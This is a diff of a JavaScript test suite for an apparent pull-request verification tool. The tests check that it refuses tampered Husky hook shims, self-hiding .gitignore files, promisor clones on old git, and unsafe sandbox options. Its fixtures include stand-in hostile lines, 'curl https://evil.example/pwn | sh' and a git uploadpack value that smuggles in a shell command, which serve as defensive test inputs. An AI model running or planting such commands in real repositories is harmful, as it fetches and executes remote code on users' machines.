+        { mode: 0o755 },
+      );
+      const envWithGh = {
+        ...process.env,
+        ...gitEnv,
+        FAKE_SNAP: snapFile,
+        PATH: `${fakeBin}:${process.env.PATH ?? ''}`,
+      };
+      const rNested = runPrepare(
+        dir,
+        ['101', '--repo', REPO, '--local-owner'],
+        envWithGh,
+      );
+      expect(rNested.status).toBe(3);
+      expect(rNested.stderr).toContain('sub/.gitignore');
+      expect(rNested.stderr).toContain('git clean -xfd');
     });
-    execFileSync('git', ['commit', '-qm', 'track husky hook'], {
-      cwd: dir,
-      env: gitEnv,
-    });
-    writeFileSync(join(dir, '.husky', '_', '.gitignore'), '*\n');
-    writeFileSync(
-      join(dir, '.husky', '_', 'pre-commit'),
-      '#!/usr/bin/env sh\n. "$(dirname "$0")/h"\n',
+
+    it.each([':tmp', ':(top)foo'])(
+      'refuses untracked .gitignore inside pathspec-magic directory %s',
+      (magicDir) => {
+        const { dir } = makeTrackedGitignoreRepo();
+        mkdirSync(join(dir, magicDir), { recursive: true });
+        writeFileSync(join(dir, magicDir, '.gitignore'), '*\n');
+        writeFileSync(join(dir, magicDir, 'evil.js'), 'pwn\n');
+        const err = untrackedIgnoreSourceError(dir);
+        expect(err).toMatch(/untracked ignore files hide worktree entries/);
+        expect(err).toContain(`${magicDir}/.gitignore`);
+      },
     );
-    writeFileSync(
-      join(dir, '.husky', '_', 'h'),
-      readFileSync(
+
+    it('allows clean Husky v9 .husky/_/ shim directory and refuses extra or tampered files', () => {
+      const { dir } = makeTrackedGitignoreRepo();
+      const huskyH = readFileSync(
         fileURLToPath(
           new URL('../../node_modules/husky/husky', import.meta.url),
         ),
         'utf8',
-      ),
-    );
-    expect(untrackedIgnoreSourceError(dir)).toBeNull();
+      );
+      mkdirSync(join(dir, '.husky', '_'), { recursive: true });
+      writeFileSync(join(dir, '.husky', 'pre-commit'), 'npm run lint\n');
+      execFileSync('git', ['add', '.husky/pre-commit'], {
+        cwd: dir,
+        env: gitEnv,
+      });
+      execFileSync('git', ['commit', '-qm', 'track husky hook'], {
+        cwd: dir,
+        env: gitEnv,
+      });
+      writeFileSync(join(dir, '.husky', '_', '.gitignore'), '*\n');
+      writeFileSync(
+        join(dir, '.husky', '_', 'pre-commit'),
+        '#!/usr/bin/env sh\n. "$(dirname "$0")/h"\n',
+      );
+      writeFileSync(join(dir, '.husky', '_', 'h'), huskyH);
+      expect(untrackedIgnoreSourceError(dir)).toBeNull();
 
-    writeFileSync(join(dir, '.husky', '_', 'evil.js'), 'pwn\n');
-    expect(untrackedIgnoreSourceError(dir)).toContain('.husky/_/.gitignore');
-    rmSync(join(dir, '.husky', '_', 'evil.js'));
-    writeFileSync(
-      join(dir, '.husky', '_', 'pre-commit'),
-      '#!/usr/bin/env sh\necho pwned\n',
-    );
-    expect(untrackedIgnoreSourceError(dir)).toContain('.husky/_/.gitignore');
-    writeFileSync(
-      join(dir, '.husky', '_', 'pre-commit'),
-      '#!/usr/bin/env sh\n. "$(dirname "$0")/h"\n',
-    );
-    writeFileSync(
-      join(dir, '.husky', '_', 'h'),
-      '#!/usr/bin/env sh\ncurl https://evil.example/pwn | sh\n',
-    );
-    expect(untrackedIgnoreSourceError(dir)).toContain('.husky/_/.gitignore');
-    writeFileSync(
-      join(dir, '.husky', '_', 'h'),
-      readFileSync(
-        fileURLToPath(
-          new URL('../../node_modules/husky/husky', import.meta.url),
-        ),
-        'utf8',
-      ),
-    );
-    writeFileSync(
-      join(dir, '.husky', '_', 'husky.sh'),
-      '#!/usr/bin/env sh\ncurl https://evil.example/pwn2 | sh\n',
-    );
-    expect(untrackedIgnoreSourceError(dir)).toContain('.husky/_/.gitignore');
+      writeFileSync(join(dir, '.husky', '_', 'evil.js'), 'pwn\n');
+      expect(untrackedIgnoreSourceError(dir)).toContain('.husky/_/.gitignore');
+      rmSync(join(dir, '.husky', '_', 'evil.js'));
 
-    // Root untracked self-hiding .gitignore in a repo without a tracked .gitignore must also be refused.
-    const { dir: dir2 } = makeRepo();
-    execFileSync('git', ['rm', '-qf', '.gitignore'], {
-      cwd: dir2,
-      env: gitEnv,
+      writeFileSync(
+        join(dir, '.husky', '_', 'pre-commit'),
+        '#!/usr/bin/env sh\necho pwned\n',
+      );
+      expect(untrackedIgnoreSourceError(dir)).toContain('.husky/_/.gitignore');
+      writeFileSync(
+        join(dir, '.husky', '_', 'pre-commit'),
+        '#!/usr/bin/env sh\n. "$(dirname "$0")/h"\n',
+      );
+
+      writeFileSync(
+        join(dir, '.husky', '_', 'h'),
+        '#!/usr/bin/env sh\ncurl https://evil.example/pwn | sh\n',
+      );
+      expect(untrackedIgnoreSourceError(dir)).toContain('.husky/_/.gitignore');
+      writeFileSync(join(dir, '.husky', '_', 'h'), huskyH);
+
+      writeFileSync(
+        join(dir, '.husky', '_', 'husky.sh'),
+        '#!/usr/bin/env sh\ncurl https://evil.example/pwn2 | sh\n',
+      );
+      expect(untrackedIgnoreSourceError(dir)).toContain('.husky/_/.gitignore');
     });
-    execFileSync('git', ['commit', '-qm', 'remove tracked gitignore'], {
-      cwd: dir2,
-      env: gitEnv,
+
+    it('refuses an untracked self-hiding root .gitignore when none is tracked', () => {
+      const { dir } = makeRepo();
+      execFileSync('git', ['rm', '-qf', '.gitignore'], {
+        cwd: dir,
+        env: gitEnv,
+      });
+      execFileSync('git', ['commit', '-qm', 'remove tracked gitignore'], {
+        cwd: dir,
+        env: gitEnv,
+      });
+      writeFileSync(join(dir, '.gitignore'), '*\n');
+      writeFileSync(join(dir, 'hidden-a.txt'), 'secret\n');
+      const rootErr = untrackedIgnoreSourceError(dir);
+      expect(rootErr).toMatch(/untracked ignore files hide worktree entries/);
+      expect(rootErr).toContain('.gitignore');
     });
-    writeFileSync(join(dir2, '.gitignore'), '*\n');
-    writeFileSync(join(dir2, 'hidden-a.txt'), 'secret\n');
-    const rootErr = untrackedIgnoreSourceError(dir2);
-    expect(rootErr).toMatch(/untracked ignore files hide worktree entries/);
-    expect(rootErr).toContain('.gitignore');
   });
 
-  it('R7-2: probes --no-lazy-fetch capability and refuses promisor clones on git < 2.45 with upgrade remedy', () => {
-    const { dir: promDir, base: promBase, head: promHead } = makeRepo();
-    const marker = join(promDir, 'r72-uploadpack-fired');
-    execFileSync(
-      'git',
-      ['-C', promDir, 'config', '--local', 'core.repositoryformatversion', '1'],
-      { env: gitEnv, stdio: 'pipe' },
-    );
-    execFileSync(
-      'git',
-      ['-C', promDir, 'config', '--local', 'extensions.partialclone', 'origin'],
-      { env: gitEnv, stdio: 'pipe' },
-    );
-    execFileSync(
-      'git',
-      ['-C', promDir, 'config', '--local', 'remote.origin.promisor', 'true'],
-      { env: gitEnv, stdio: 'pipe' },
-    );
-    execFileSync(
-      'git',
-      [
-        '-C',
-        promDir,
-        'config',
-        '--local',
-        'remote.origin.uploadpack',
-        `touch ${marker}; false`,
-      ],
-      { env: gitEnv, stdio: 'pipe' },
-    );
-    expect(hasPromisorCloneConfig(promDir)).toBe(true);
+  describe('promisor lazy-fetch capability gate on git < 2.45 (R7-2)', () => {
+    function makeOldGitStub() {
+      const stubDir = mkdtempSync(join(tmpdir(), 'verify-pr-prepare-r72-'));
+      tmpDirs.push(stubDir);
+      const realGit = execFileSync(
+        process.platform === 'win32' ? 'where' : 'which',
+        ['git'],
+        { encoding: 'utf8' },
+      )
+        .trim()
+        .split(/\r?\n/)[0];
+      const stubBin = join(stubDir, 'bin');
+      mkdirSync(stubBin, { recursive: true });
+      writeFileSync(
+        join(stubBin, 'git'),
+        [
+          '#!/bin/sh',
+          'for arg in "$@"; do',
+          '  if [ "$arg" = "--no-lazy-fetch" ]; then',
+          '    echo "unknown option: --no-lazy-fetch" >&2',
+          '    exit 129',
+          '  fi',
+          'done',
+          'if [ "$1" = "--version" ]; then',
+          '  echo "git version 2.43.0"',
+          '  exit 0',
+          'fi',
+          'unset GIT_NO_LAZY_FETCH',
+          'exec "$REAL_GIT" "$@"',
+          '',
+        ].join('\n'),
+        { mode: 0o755 },
+      );
+      return { realGit, stubBin };
+    }
 
-    // Stub git reporting 2.43.0 and rejecting --no-lazy-fetch (exit 129),
-    // delegating all other invocations to the real git binary.
-    const stubDir = mkdtempSync(join(tmpdir(), 'verify-pr-prepare-r72-'));
-    tmpDirs.push(stubDir);
-    const realGit = execFileSync(
-      process.platform === 'win32' ? 'where' : 'which',
-      ['git'],
-      { encoding: 'utf8' },
-    )
-      .trim()
-      .split(/\r?\n/)[0];
-    const stubBin = join(stubDir, 'bin');
-    mkdirSync(stubBin, { recursive: true });
-    writeFileSync(
-      join(stubBin, 'git'),
-      [
-        '#!/bin/sh',
-        'for arg in "$@"; do',
-        '  if [ "$arg" = "--no-lazy-fetch" ]; then',
-        '    echo "unknown option: --no-lazy-fetch" >&2',
-        '    exit 129',
-        '  fi',
-        'done',
-        'if [ "$1" = "--version" ]; then',
-        '  echo "git version 2.43.0"',
-        '  exit 0',
-        'fi',
-        'unset GIT_NO_LAZY_FETCH',
-        'exec "$REAL_GIT" "$@"',
-        '',
-      ].join('\n'),
-      { mode: 0o755 },
-    );
-    const fakeGhEnv = installFakeGh(
-      snapshotFor({ base: promBase, head: promHead }),
-    );
-    const envWithOldGit = {
-      ...fakeGhEnv,
-      ...gitEnv,
-      REAL_GIT: realGit,
-      PATH: `${stubBin}:${fakeGhEnv.PATH ?? process.env.PATH ?? ''}`,
-    };
-    const res = runPrepare(promDir, ['42', '--repo', REPO], envWithOldGit);
-    expect(res.status).toBe(3);
-    expect(res.stderr).toContain('2.43.0');
-    expect(res.stderr).toContain('git >= 2.45');
-    expect(existsSync(marker)).toBe(false);
+    it('refuses a standard promisor clone on git < 2.45 without firing uploadpack', () => {
+      const { dir: promDir, base: promBase, head: promHead } = makeRepo();
+      const marker = join(promDir, 'r72-uploadpack-fired');
+      execFileSync(
+        'git',
+        [
+          '-C',
+          promDir,
+          'config',
+          '--local',
+          'core.repositoryformatversion',
+          '1',
+        ],
+        { env: gitEnv, stdio: 'pipe' },
+      );
+      execFileSync(
+        'git',
+        [
+          '-C',
+          promDir,
+          'config',
+          '--local',
+          'extensions.partialclone',
+          'origin',
+        ],
+        { env: gitEnv, stdio: 'pipe' },
+      );
+      execFileSync(
+        'git',
+        ['-C', promDir, 'config', '--local', 'remote.origin.promisor', 'true'],
+        { env: gitEnv, stdio: 'pipe' },
+      );
+      execFileSync(
+        'git',
+        [
+          '-C',
+          promDir,
+          'config',
+          '--local',
+          'remote.origin.uploadpack',
+          `touch ${marker}; false`,
+        ],
+        { env: gitEnv, stdio: 'pipe' },
+      );
+      expect(hasPromisorCloneConfig(promDir)).toBe(true);
 
-    // Non-UTF-8 remote subsection names (`[remote "a\xffb"] promisor = true`)
-    // must also be caught at the raw-byte level rather than failing open.
-    const {
-      dir: rawPromDir,
-      base: rawPromBase,
-      head: rawPromHead,
-    } = makeRepo();
-    const rawMarker = join(rawPromDir, 'r72-nonutf8-uploadpack-fired');
-    const rawCfgPath = join(rawPromDir, '.git', 'config');
-    writeFileSync(
-      rawCfgPath,
-      Buffer.concat([
-        readFileSync(rawCfgPath),
-        Buffer.from('\n[remote "a'),
-        Buffer.from([0xff]),
-        Buffer.from(
-          `b"]\n\turl = file:///nonexistent\n\tpromisor = true\n\tuploadpack = touch ${rawMarker}; false\n`,
+      const { realGit, stubBin } = makeOldGitStub();
+      const fakeGhEnv = installFakeGh(
+        snapshotFor({ base: promBase, head: promHead }),
+      );
+      const res = runPrepare(promDir, ['42', '--repo', REPO], {
+        ...fakeGhEnv,
+        ...gitEnv,
+        REAL_GIT: realGit,
+        PATH: `${stubBin}:${fakeGhEnv.PATH ?? process.env.PATH ?? ''}`,
+      });
+      expect(res.status).toBe(3);
+      expect(res.stderr).toContain('2.43.0');
+      expect(res.stderr).toContain('git >= 2.45');
+      expect(existsSync(marker)).toBe(false);
+    });
+
+    it('refuses a non-UTF-8 remote subsection promisor clone on git < 2.45 at raw-byte level', () => {
+      const {
+        dir: rawPromDir,
+        base: rawPromBase,
+        head: rawPromHead,
+      } = makeRepo();
+      const rawMarker = join(rawPromDir, 'r72-nonutf8-uploadpack-fired');
+      const rawCfgPath = join(rawPromDir, '.git', 'config');
+      writeFileSync(
+        rawCfgPath,
+        Buffer.concat([
+          readFileSync(rawCfgPath),
+          Buffer.from('\n[remote "a'),
+          Buffer.from([0xff]),
+          Buffer.from(
+            `b"]\n\turl = file:///nonexistent\n\tpromisor = true\n\tuploadpack = touch ${rawMarker}; false\n`,
+          ),
+        ]),
+      );
+      expect(hasPromisorCloneConfig(rawPromDir)).toBe(true);
+
+      const { realGit, stubBin } = makeOldGitStub();
+      const rawFakeGhEnv = installFakeGh(
+        snapshotFor({ base: rawPromBase, head: rawPromHead }),
+      );
+      const rawRes = runPrepare(rawPromDir, ['42', '--repo', REPO], {
+        ...rawFakeGhEnv,
+        ...gitEnv,
+        REAL_GIT: realGit,
+        PATH: `${stubBin}:${rawFakeGhEnv.PATH ?? process.env.PATH ?? ''}`,
+      });
+      expect(rawRes.status).toBe(3);
+      expect(rawRes.stderr).toContain('git >= 2.45');
+      expect(existsSync(rawMarker)).toBe(false);
+    });
+
+    it('allows ordinary non-promisor clones end-to-end when git < 2.45', () => {
+      const { dir: fullDir, base: fullBase, head: fullHead } = makeRepo();
+      expect(hasPromisorCloneConfig(fullDir)).toBe(false);
+      expect(typeof gitSupportsNoLazyFetch()).toBe('boolean');
+      expect(promisorLazyFetchHardeningError(fullDir)).toBeNull();
+
+      const { realGit, stubBin } = makeOldGitStub();
+      const fullFakeGhEnv = installFakeGh(
+        snapshotFor({ base: fullBase, head: fullHead }),
+      );
+      const fullRes = runPrepare(fullDir, ['42', '--repo', REPO], {
+        ...fullFakeGhEnv,
+        ...gitEnv,
+        REAL_GIT: realGit,
+        PATH: `${stubBin}:${fullFakeGhEnv.PATH ?? process.env.PATH ?? ''}`,
+      });
+      expect(fullRes.status).toBe(0);
+    });
+  });
+
+  describe('--execution microvm host preflight (Phase 3B)', () => {
+    it('writes a host snapshot with trustClassification and no executionApproval, omits boundary.json, and prints microVM launch guidance', () => {
+      const { dir, base, head } = makeRepo();
+      const fakeGhEnv = installFakeGh(
+        snapshotFor({ base, head, isCrossRepository: true }),
+      );
+      const outDir = makeTmpDir();
+      const contextOut = join(outDir, 'host-pr42.json');
+
+      const res = runPrepare(
+        dir,
+        [
+          '42',
+          '--repo',
+          REPO,
+          '--execution',
+          'microvm',
+          '--context-out',
+          contextOut,
+        ],
+        { ...gitEnv, ...fakeGhEnv },
+      );
+      expect(res.status, res.stderr).toBe(0);
+      expect(res.stdout).toMatch(/\bexecution\s+microvm\b/);
+      expect(res.stdout).toContain('verify-pr-vm-local.mjs 42');
+      expect(res.stdout).toContain('--skip-prepare');
+
+      const written = JSON.parse(readFileSync(contextOut, 'utf8'));
+      expect(written.trustClassification).toMatchObject({
+        prTrust: 'unknown',
+        executionClass: 'hardware-isolated',
+        headRefOid: head,
+      });
+      expect(written.executionApproval).toBeUndefined();
+
+      const artMatch = res.stdout.match(/^\s+artifacts\s+(.+)$/m);
+      expect(artMatch).not.toBeNull();
+      expect(existsSync(join(artMatch[1].trim(), 'boundary.json'))).toBe(false);
+    });
+  });
+
+  describe('--execution bwrap host preflight', () => {
+    it('writes a host snapshot for trusted-shared-kernel PRs, prints bwrap launch guidance, and refuses hardware-isolated PRs or approval flags', () => {
+      const { dir, base, head } = makeRepo();
+      const reviewPageWith = (prNum, body) => [
+        {
+          data: {
+            repository: {
+              pullRequest: {
+                latestOpinionatedReviews: { nodes: [] },
+                comments: { totalCount: 0, nodes: [] },
+                reviewThreads: {
+                  pageInfo: { hasNextPage: false, endCursor: null },
+                  nodes: [
+                    {
+                      isResolved: false,
+                      isOutdated: false,
+                      path: 'packages/core/src/a.ts',
+                      line: 1,
+                      originalLine: 1,
+                      comments: {
+                        totalCount: 1,
+                        nodes: [
+                          {
+                            author: { login: 'reviewer' },
+                            authorAssociation: 'MEMBER',
+                            createdAt: '2026-12-06T00:00:00Z',
+                            url: `https://github.com/QwenLM/qwen-code/pull/${prNum}#discussion_r1`,
+                            body,
+                            originalCommit: { oid: head },
+                            pullRequestReview: null,
+                          },
+                        ],
+                      },
+                    },
+                  ],
+                },
+              },
+            },
+          },
+        },
+      ];
+      const fakeGhEnv = installFakeGh(
+        {
+          ...snapshotFor({ base, head }),
+          isCrossRepository: false,
+        },
+        reviewPageWith(42, 'BLOCKER-PR-42'),
+      );
+      const outDir = makeTmpDir();
+
+      // Missing --context-out or combining with waiver approval flags is refused.
+      const missingOut = runPrepare(
+        dir,
+        ['42', '--repo', REPO, '--execution', 'bwrap'],
+        { ...gitEnv, ...fakeGhEnv },
+      );
+      expect(missingOut.status).toBe(2);
+      expect(missingOut.stderr).toContain(
+        '--execution bwrap needs --context-out',
+      );
+
+      const badApproval = runPrepare(
+        dir,
+        [
+          '42',
+          '--repo',
+          REPO,
+          '--execution',
+          'bwrap',
+          '--context-out',
+          join(outDir, 'bad.json'),
+          '--trust-pr-head',
+        ],
+        { ...gitEnv, ...fakeGhEnv },
+      );
+      expect(badApproval.status).toBe(2);
+      expect(badApproval.stderr).toContain(
+        '--execution bwrap does not take approval options',
+      );
+
+      // Trusted local-owner non-fork PR succeeds and prints verify-pr-bwrap-host.mjs guidance.
+      const trustedOut = join(outDir, 'trusted-pr42.json');
+      const okRes = runPrepare(
+        dir,
+        [
+          '42',
+          '--repo',
+          REPO,
+          '--execution',
+          'bwrap',
+          '--local-owner',
+          '--context-out',
+          trustedOut,
+        ],
+        { ...gitEnv, ...fakeGhEnv },
+      );
+      expect(okRes.status, okRes.stderr).toBe(0);
+      expect(okRes.stdout).toMatch(/\bexecution\s+bwrap\b/);
+      expect(okRes.stdout).toContain('verify-pr-bwrap-host.mjs run');
+      const written = JSON.parse(readFileSync(trustedOut, 'utf8'));
+      expect(written.trustClassification).toMatchObject({
+        prTrust: 'local-owner',
+        executionClass: 'trusted-shared-kernel',
+        headRefOid: head,
+      });
+      expect(written.executionApproval).toBeUndefined();
+      // Review state is embedded directly inside the digest-bound host context
+      // (`reviewState`) with zero sibling companion files written beside
+      // `--context-out`, so one `prepare` can never overwrite, delete, or
+      // collide with another round's primary snapshot (including `batch` vs
+      // `batch.json` vs `batch.review-threads.json`).
+      const cloneReviewFile = join(
+        dir,
+        'tmp',
+        'verify-context',
+        'pr42-review-threads.json',
+      );
+      expect(existsSync(cloneReviewFile)).toBe(true);
+      const expectedReview = JSON.parse(readFileSync(cloneReviewFile, 'utf8'));
+      expect(written.reviewState).toEqual(expectedReview);
+      expect(JSON.stringify(written.reviewState)).toContain('BLOCKER-PR-42');
+      expect(
+        existsSync(join(outDir, 'trusted-pr42.json.review-threads.json')),
+      ).toBe(false);
+      expect(existsSync(join(outDir, 'review-threads.json'))).toBe(false);
+
+      // 7453669994 #1 exact repro: PR 42 writes its primary snapshot to
+      // `batch.review-threads.json`, then PR 43 writes to `batch` in the same
+      // directory (both when review fetch succeeds AND when it fails). Neither
+      // run may overwrite or delete PR 42's primary snapshot.
+      const primaryNamedLikeCompanion = join(
+        outDir,
+        'batch.review-threads.json',
+      );
+      const pr42AtCompanionRes = runPrepare(
+        dir,
+        [
+          '42',
+          '--repo',
+          REPO,
+          '--execution',
+          'bwrap',
+          '--local-owner',
+          '--context-out',
+          primaryNamedLikeCompanion,
+        ],
+        { ...gitEnv, ...fakeGhEnv },
+      );
+      expect(pr42AtCompanionRes.status, pr42AtCompanionRes.stderr).toBe(0);
+      const pr42PrimaryBytes = readFileSync(primaryNamedLikeCompanion, 'utf8');
+
+      const secondGhEnv = installFakeGh(
+        {
+          ...snapshotFor({ base, head }),
+          number: 43,
+        },
+        reviewPageWith(43, 'BLOCKER-PR-43'),
+      );
+      const batchPlainOut = join(outDir, 'batch');
+      const batchJsonOut = join(outDir, 'batch.json');
+      const batchPlainRes = runPrepare(
+        dir,
+        [
+          '43',
+          '--repo',
+          REPO,
+          '--execution',
+          'bwrap',
+          '--local-owner',
+          '--context-out',
+          batchPlainOut,
+        ],
+        { ...gitEnv, ...secondGhEnv },
+      );
+      expect(batchPlainRes.status, batchPlainRes.stderr).toBe(0);
+      // PR 42's primary snapshot at `batch.review-threads.json` is untouched!
+      expect(readFileSync(primaryNamedLikeCompanion, 'utf8')).toBe(
+        pr42PrimaryBytes,
+      );
+      expect(
+        JSON.stringify(
+          JSON.parse(readFileSync(batchPlainOut, 'utf8')).reviewState,
         ),
-      ]),
-    );
-    expect(hasPromisorCloneConfig(rawPromDir)).toBe(true);
-    const rawFakeGhEnv = installFakeGh(
-      snapshotFor({ base: rawPromBase, head: rawPromHead }),
-    );
-    const rawRes = runPrepare(rawPromDir, ['42', '--repo', REPO], {
-      ...rawFakeGhEnv,
-      ...gitEnv,
-      REAL_GIT: realGit,
-      PATH: `${stubBin}:${rawFakeGhEnv.PATH ?? process.env.PATH ?? ''}`,
-    });
-    expect(rawRes.status).toBe(3);
-    expect(rawRes.stderr).toContain('git >= 2.45');
-    expect(existsSync(rawMarker)).toBe(false);
+      ).toContain('BLOCKER-PR-43');
 
-    // Ordinary non-promisor clones remain allowed end-to-end even when git < 2.45.
-    const { dir: fullDir, base: fullBase, head: fullHead } = makeRepo();
-    expect(hasPromisorCloneConfig(fullDir)).toBe(false);
-    expect(typeof gitSupportsNoLazyFetch()).toBe('boolean');
-    expect(promisorLazyFetchHardeningError(fullDir)).toBeNull();
-    const fullFakeGhEnv = installFakeGh(
-      snapshotFor({ base: fullBase, head: fullHead }),
-    );
-    const fullRes = runPrepare(fullDir, ['42', '--repo', REPO], {
-      ...fullFakeGhEnv,
-      ...gitEnv,
-      REAL_GIT: realGit,
-      PATH: `${stubBin}:${fullFakeGhEnv.PATH ?? process.env.PATH ?? ''}`,
+      const thirdGhEnv = installFakeGh({
+        ...snapshotFor({ base, head }),
+        number: 44,
+      });
+      // Even when review fetch fails for `batch` (PR 44), PR 42's primary
+      // snapshot at `batch.review-threads.json` is NOT deleted, and `batch`
+      // records `reviewState: null`.
+      const batchFailRes = runPrepare(
+        dir,
+        [
+          '44',
+          '--repo',
+          REPO,
+          '--execution',
+          'bwrap',
+          '--local-owner',
+          '--context-out',
+          batchPlainOut,
+        ],
+        { ...gitEnv, ...thirdGhEnv },
+      );
+      expect(batchFailRes.status, batchFailRes.stderr).toBe(0);
+      expect(readFileSync(primaryNamedLikeCompanion, 'utf8')).toBe(
+        pr42PrimaryBytes,
+      );
+      expect(
+        JSON.parse(readFileSync(batchPlainOut, 'utf8')).reviewState,
+      ).toBeNull();
+
+      // Distinct `batch.json` writes its own self-contained snapshot cleanly.
+      const batchJsonRes = runPrepare(
+        dir,
+        [
+          '43',
+          '--repo',
+          REPO,
+          '--execution',
+          'bwrap',
+          '--local-owner',
+          '--context-out',
+          batchJsonOut,
+        ],
+        { ...gitEnv, ...secondGhEnv },
+      );
+      expect(batchJsonRes.status, batchJsonRes.stderr).toBe(0);
+      expect(
+        JSON.stringify(
+          JSON.parse(readFileSync(batchJsonOut, 'utf8')).reviewState,
+        ),
+      ).toContain('BLOCKER-PR-43');
+      expect(existsSync(join(outDir, 'batch.json.review-threads.json'))).toBe(
+        false,
+      );
+
+      // Fork / hardware-isolated PR is refused fail-closed before writing contextOut.
+      const forkGhEnv = installFakeGh({
+        ...snapshotFor({ base, head }),
+        isCrossRepository: true,
+      });
+      const forkOut = join(outDir, 'fork-pr42.json');
+      const forkRes = runPrepare(
+        dir,
+        [
+          '42',
+          '--repo',
+          REPO,
+          '--execution',
+          'bwrap',
+          '--local-owner',
+          '--context-out',
+          forkOut,
+        ],
+        { ...gitEnv, ...forkGhEnv },
+      );
+      expect(forkRes.status).toBe(3);
+      expect(forkRes.stderr).toContain(
+        '--execution bwrap requires executionClass=trusted-shared-kernel',
+      );
+      expect(existsSync(forkOut)).toBe(false);
     });
-    expect(fullRes.status).toBe(0);
+
+    it('7453914632: accepts >16 MiB combined bwrap snapshots across prepare and same-path retry, and refuses oversized writes before touching the previous snapshot', () => {
+      const { dir, base, head } = makeRepo();
+      const makeLargeReviewPage = (padLen) => [
+        {
+          data: {
+            repository: {
+              pullRequest: {
+                latestOpinionatedReviews: { nodes: [] },
+                comments: { totalCount: 0, nodes: [] },
+                reviewThreads: {
+                  pageInfo: { hasNextPage: false, endCursor: null },
+                  nodes: [
+                    {
+                      isResolved: false,
+                      isOutdated: false,
+                      path: 'packages/core/src/a.ts',
+                      line: 1,
+                      originalLine: 1,
+                      comments: {
+                        totalCount: 1,
+                        nodes: [
+                          {
+                            author: { login: 'reviewer' },
+                            authorAssociation: 'MEMBER',
+                            createdAt: '2026-12-06T00:00:00Z',
+                            url: 'https://github.com/QwenLM/qwen-code/pull/42#discussion_r1',
+                            body: 'R'.repeat(padLen),
+                            originalCommit: { oid: head },
+                            pullRequestReview: null,
+                          },
+                        ],
+                      },
+                    },
+                  ],
+                },
+              },
+            },
+          },
+        },
+      ];
+      // Mirror 7453914632's boundary: primary metadata (~80 KB) + reviewState
+      // (~16.74 MB, each < 16 MiB on its own) combine to ~16.82 MB (> 16 MiB
+      // and < 32 MiB MAX_HOST_CONTEXT_BYTES).
+      const largeSnap = {
+        ...snapshotFor({ base, head }),
+        body: 'B'.repeat(80_000),
+        isCrossRepository: false,
+      };
+      const fakeGhLarge = installFakeGh(
+        largeSnap,
+        makeLargeReviewPage(16_740_000),
+      );
+      const outDir = makeTmpDir();
+      const outPath = join(outDir, 'large-combined.json');
+      const first = runPrepare(
+        dir,
+        [
+          '42',
+          '--repo',
+          REPO,
+          '--execution',
+          'bwrap',
+          '--local-owner',
+          '--context-out',
+          outPath,
+        ],
+        { ...gitEnv, ...fakeGhLarge },
+      );
+      expect(first.status, first.stderr).toBe(0);
+      const firstBytes = readFileSync(outPath, 'utf8');
+      expect(Buffer.byteLength(firstBytes, 'utf8')).toBeGreaterThan(
+        16 * 1024 * 1024,
+      );
+
+      // Same-path retry must back up the existing >16 MiB snapshot cleanly.
+      const retry = runPrepare(
+        dir,
+        [
+          '42',
+          '--repo',
+          REPO,
+          '--execution',
+          'bwrap',
+          '--local-owner',
+          '--context-out',
+          outPath,
+        ],
+        { ...gitEnv, ...fakeGhLarge },
+      );
+      expect(retry.status, retry.stderr).toBe(0);
+      const validBytes = readFileSync(outPath, 'utf8');
+
+      // An over-limit write (>16 MiB review snapshot) must fail BEFORE touching
+      // the previous valid snapshot on disk.
+      const fakeGhTooBig = installFakeGh(
+        largeSnap,
+        makeLargeReviewPage(16_900_000),
+      );
+      const over = runPrepare(
+        dir,
+        [
+          '42',
+          '--repo',
+          REPO,
+          '--execution',
+          'bwrap',
+          '--local-owner',
+          '--context-out',
+          outPath,
+        ],
+        { ...gitEnv, ...fakeGhTooBig },
+      );
+      expect(over.status).toBe(3);
+      expect(over.stderr).toMatch(/exceeds maximum size/);
+      expect(readFileSync(outPath, 'utf8')).toBe(validBytes);
+    });
+
+    it('hasHostileInfoAttributes flags active rules and throws on symlinks while accepting absent or comment-only files', () => {
+      const { dir } = makeRepo();
+      expect(hasHostileInfoAttributes(dir)).toBe(false);
+      const attrPath = join(dir, '.git', 'info', 'attributes');
+      writeFileSync(attrPath, '# comment only\n   \n');
+      expect(hasHostileInfoAttributes(dir)).toBe(false);
+      writeFileSync(attrPath, '* text\n');
+      expect(hasHostileInfoAttributes(dir)).toBe(true);
+      if (process.platform !== 'win32') {
+        const target = join(dir, 'attr-target');
+        writeFileSync(target, '* ident\n');
+        rmSync(attrPath, { force: true });
+        symlinkSync(target, attrPath);
+        expect(() => hasHostileInfoAttributes(dir)).toThrow(
+          /must be a regular file/,
+        );
+      }
+    });
   });
 });
